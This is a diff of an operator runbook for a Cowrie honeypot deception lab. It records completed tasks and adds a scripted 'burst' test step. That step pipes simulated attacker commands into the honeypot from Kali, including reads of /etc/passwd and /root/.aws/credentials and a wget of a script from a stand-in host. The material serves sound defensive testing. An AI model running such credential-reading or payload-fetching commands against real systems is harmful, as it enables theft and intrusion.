@@ -30,10 +30,10 @@ Claude finishes every independent step first and continues with whatever depends
 | OT-05 | Install the firewall executor | NOW |
 | OT-06 | Inventory the running containers and Docker networks | NOW |
 | OT-07 | Back up the platform database | DUE before OT-11 (the new ai-core migrates the schema to v3, D-278) |
-| OT-08 | Rebuild the Cowrie image with extension v3 and restart Cowrie | DUE again (activation of D-244); done for `8d704c66` and `afad9d0` on 2026-11-22 |
+| OT-08 | Rebuild the Cowrie image with extension v3 and restart Cowrie | Done: the D-244 activation build ran with OT-11 (`b875c10`, trial 53/53), and OT-11's health check shows all eight profiles bound (2026-11-22) |
 | OT-09 | Lab verification of every deception action (VM and Kali) | Done: run 2 passed on 2026-11-22 (D-244); run 1 found the D-242 defect |
 | OT-10 | Phase 14 live verification (L14-1 to L14-8) | LATER (after OT-08; OT-03 to OT-05 done) |
-| OT-11 | Start the application stack and step through shadow → act-frozen → act-learn (L15) | DUE after the Phase 15 v2 commit |
+| OT-11 | Start the application stack and step through shadow → act-frozen → act-learn (L15) | Done 2026-11-22: L15-1 to L15-8 pass, burst included (step h) |
 | OT-12 | Decide where persona campaigns run, then run or authorize them | Decision NOW; runs LATER (Phase 13C) |
 | OT-13 | Optional human attacker sessions from Kali | LATER (Phase 13C) |
 | OT-14 | Approve the persona library and the Phase 13C acceptance plan | LATER (after T0/T1) |
@@ -426,7 +426,7 @@ Claude finishes every independent step first and continues with whatever depends
 6. **Verify:** Claude checks every output against Phase 14 spec §6.
 7. **Send back:** every command's output, labelled L14-1 to L14-8.
 
-## OT-11 — Start the stack and step through the agent modes (DUE after the Phase 15 v2 commit)
+## OT-11 — Start the stack and step through the agent modes (done 2026-11-22, including step h)
 
 1. **Why:** this proves in the lab that the learning agent is the live decision-maker and that its modes behave as specified: Phase 15 v2 checks L15-1 to L15-8. Until it passes, Phase 15 v2 stays BLOCKED (D-288).
 2. **What:** build and start the application stack, then run one Kali session in each of `shadow`, `act-frozen` and `act-learn`, plus one with the controller stopped. Check each with the helper, test the network boundary from Kali, and clean up.
@@ -454,12 +454,13 @@ Claude finishes every independent step first and continues with whatever depends
      ```bash
      git log -1 --oneline
      git status --short --untracked-files=no
+     mkdir -p data/app/state/safety_guard
      sudo -E deploy/build.sh
      sudo docker compose --profile application up -d
      sudo docker compose --profile application ps
      .venv/bin/python scripts/phase15v2/lab_checks.py health
      ```
-     `git log` must show the commit Claude named, and `git status` must print nothing.
+     `git log` must show the commit Claude named, and `git status` must print nothing. Run `mkdir` as yourself, not with sudo. Otherwise Docker creates the guard's state directory as root at the first `up`, and the guard, which runs as uid 1000, crash-loops on `PermissionError` (run 1, D-289).
    - **b. Shadow** (the default mode; it creates the empty live table `data/app/state/adaptive/qtable.json`):
      ```bash
      grep '^ORCHESTRATOR_MODE=' .env
@@ -516,6 +517,26 @@ Claude finishes every independent step first and continues with whatever depends
      rm -rf data/app/state/adaptive/probe data/app/state/adaptive/scratch
      ls data/app/state/adaptive
      ```
+   - **h. Scripted burst (L15-8, added after run 1).** act-frozen with the probe table again, then the same six lines sent at once, as a bot would. On the VM:
+     ```bash
+     sudo docker compose --profile application exec -T ai-core python3 -m ai_core.adaptive.cli probe-table --prefer 5 --out /app/state/adaptive/probe/qtable.json
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d' .env
+     printf 'ORCHESTRATOR_MODE=act-frozen\nADAPTIVE_QTABLE=/app/state/adaptive/probe/qtable.json\nADAPTIVE_QTABLE_SHA256=%s\n' "$(sha256sum data/app/state/adaptive/probe/qtable.json | cut -d' ' -f1)" >> .env
+     sudo docker compose --profile application up -d ai-core
+     ```
+     On Kali (ssh reads the password from the terminal; the piped lines are sent the moment you are logged in):
+     ```bash
+     printf 'uname -a\ncat /etc/passwd\nls -la /root\ncat /root/.aws/credentials\nwget http://example.invalid/x.sh\nexit\n' | ssh -tt -p 2222 <user>@10.77.10.10
+     ```
+     On the VM, measure, then go back to shadow, delete the probe table and show the guard's first log lines:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py burst --last-session
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d' .env
+     echo 'ORCHESTRATOR_MODE=shadow' >> .env
+     sudo docker compose --profile application up -d ai-core
+     rm -rf data/app/state/adaptive/probe
+     sudo docker compose --profile application logs --no-color safety-guard 2>&1 | head -40
+     ```
 5. **Expected:**
    - **a:** the build log shows `PASSED (successes=53)`. `ps` shows the five services `running` (Cowrie `healthy`). `health` ends with `PASS`: the APIs answer 200 with their token and 401 without, the guard refuses without its token, the controller's policy is valid and binds all 8 profiles, and the agent reports `shadow`.
    - **b (shadow):** `PASS`. There is an `opening` decision and at least one `command` decision. Nothing was submitted, no transition was recorded, and the table is unchanged. On Kali, `cat /root/.aws/credentials` says `No such file or directory`.
@@ -523,8 +544,9 @@ Claude finishes every independent step first and continues with whatever depends
    - **d (act-learn):** `learn` ends `PASS`: transitions with all seven reward components, a terminal one after `exit`, the table changed since the start checkpoint, and no traceability gap (L15-5). `--resume-check` ends `PASS`: the restart loaded exactly the table saved at shutdown.
    - **e:** `controller-down` ends `PASS`: the session was ingested to its close and nothing was applied. Decisions were recorded with P(s) = {No-op} (fail closed, D-287), or `failed / controller_unreachable` for a request already in flight. The agent reports the controller unreachable. The final `learn` ends `PASS` again (recovery).
    - **f:** only port 2222 reports `succeeded`/`open`; every other port is refused or times out.
-   - **g:** `ls` shows `qtable.json` and `checkpoints` (no `probe`, no `scratch`).
-6. **Verify:** `docs/phases/evidence/phase15v2_lab.json` has entries L15-1, L15-2, L15-3, L15-4, L15-4-resume, L15-5, L15-6 and L15-8, each with `"pass": true`:
+   - **g:** `ls` shows `qtable.json` (no `probe`, no `scratch`). A `checkpoints` folder appears only after act-learn has run on the default table.
+   - **h:** `burst` ends `PASS`. It is a measurement, not a judgement: its output lists the latency of every submitted decision (`ingest_ms`: Cowrie event → batch commit; `decide_ms`; `apply_ms`; `effect_to_command_ms`) and `ended_before_effect`, the applied decisions after whose `profile_applied` event no command ran. If the whole burst arrives within a few hundred milliseconds of the login, the transcript shows `No such file or directory` for the decoy, because the session finished before PROFILE_D applied. That is the burst limitation being measured (ARCHITECTURE §4), not a failure.
+6. **Verify:** `docs/phases/evidence/phase15v2_lab.json` has entries L15-1, L15-2, L15-3, L15-4, L15-4-resume, L15-5, L15-6, L15-8 and (after step h) L15-8-burst, each with `"pass": true`:
    ```bash
    python3 -c "import json; d=json.load(open('docs/phases/evidence/phase15v2_lab.json')); [print(k, v['pass'], v['reasons']) for k, v in sorted(d['checks'].items())]"
    ```
@@ -533,7 +555,8 @@ Claude finishes every independent step first and continues with whatever depends
    - the `ps` output;
    - the last line of every helper run, and the whole output of any run that ends in `FAIL`;
    - the four Kali transcripts (shadow, act-frozen, act-learn, controller down) and the `nc` output;
-   - the verify output.
+   - the verify output;
+   - for step h: the burst transcript, the helper's last line, and the first 40 lines of the guard's log (step h's last command). The guard was `restarting` during the first health run of run 1, at 12:14 UTC.
 
    `phase15v2_lab.json` is in the repository working tree, so Claude can read it directly once you say it is done.
 
